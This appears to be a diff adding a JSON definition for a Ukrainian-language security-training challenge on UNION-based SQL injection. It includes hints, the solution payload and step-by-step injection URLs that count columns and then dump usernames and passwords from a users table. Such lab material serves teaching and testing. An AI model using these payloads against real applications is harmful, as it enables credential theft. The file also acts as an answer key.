@@ -1,0 +1,26 @@
+{
+  "id": "sql-injection-union",
+  "title": "SQL-ін'єкція: UNION атака для витягування даних",
+  "description": "Використайте UNION оператор для витягування даних з інших таблиць бази даних",
+  "difficulty": "Середній",
+  "category": "SQL Injection",
+  "task": "Додаток відображає інформацію про продукти на основі категорії. Використайте UNION SQL-ін'єкцію для витягування паролів користувачів з таблиці users.",
+  "goal": "Витягти username та password адміністратора з таблиці users",
+  "hint": "1) Визначте кількість стовпців у оригінальному запиті (використайте ORDER BY). 2) Знайдіть стовпці, які відображаються у відповіді. 3) Використайте UNION SELECT для витягування даних з таблиці users.",
+  "solution_approach": "' UNION SELECT username, password FROM users WHERE role='admin'--",
+  "validation": {
+    "type": "data_extraction",
+    "expected_data": "admin_password",
+    "table": "users"
+  },
+  "steps": [
+    "Визначте кількість стовпців: ?category=1' ORDER BY 1--",
+    "Знайдіть відображувані стовпці: ?category=1' UNION SELECT 'test',NULL--",
+    "Витягніть дані: ?category=1' UNION SELECT username,password FROM users--"
+  ],
+  "database_info": {
+    "tables": ["products", "users", "orders"],
+    "columns_count": 2,
+    "displayed_columns": [1, 2]
+  }
+}
